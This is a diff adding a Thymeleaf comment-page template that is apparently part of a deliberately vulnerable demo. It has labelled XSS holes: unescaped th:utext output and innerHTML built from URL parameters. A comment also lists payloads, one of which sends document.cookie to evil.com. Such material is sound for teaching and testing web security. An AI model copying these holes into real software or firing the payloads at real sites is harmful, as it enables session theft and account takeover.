@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html xmlns:th="http://www.thymeleaf.org">
+<head>
+    <title>Post a Comment</title>
+</head>
+<body>
+<h1>Comment Section</h1>
+
+<form action="/comment" method="GET">
+    <label>Name: <input type="text" name="author" th:value="${author}" /></label><br/>
+    <label>Comment: <textarea name="text" rows="4" cols="50"></textarea></label><br/>
+    <button type="submit">Post Comment</button>
+</form>
+
+<hr/>
+<h2>Comments:</h2>
+
+<!-- VULNERABILITY: Reflected/Stored XSS via th:utext (no HTML escaping) -->
+<!--
+    Payloads:
+    /comment?author=hacker&text=<script>document.location='https://evil.com?c='+document.cookie</script>
+    /comment?text=<img src="x" onerror="alert('XSS by '+document.domain)">
+-->
+<div class="comment">
+    <strong>Author: </strong>
+    <!-- VULNERABILITY: th:utext - renders HTML unescaped -->
+    <span th:utext="${author}">Anonymous</span>
+    <p th:utext="${commentText}">No comment</p>
+</div>
+
+<!-- VULNERABILITY: DOM-based XSS via innerHTML -->
+<script>
+    var params = new URLSearchParams(window.location.search);
+    var commentText = params.get('text') || '';
+    var authorName  = params.get('author') || 'Anonymous';
+
+    // VULNERABILITY: Direct innerHTML assignment with unvalidated input
+    document.querySelector('.comment').innerHTML =
+        '<strong>' + authorName + '</strong><p>' + commentText + '</p>';
+</script>
+</body>
+</html>
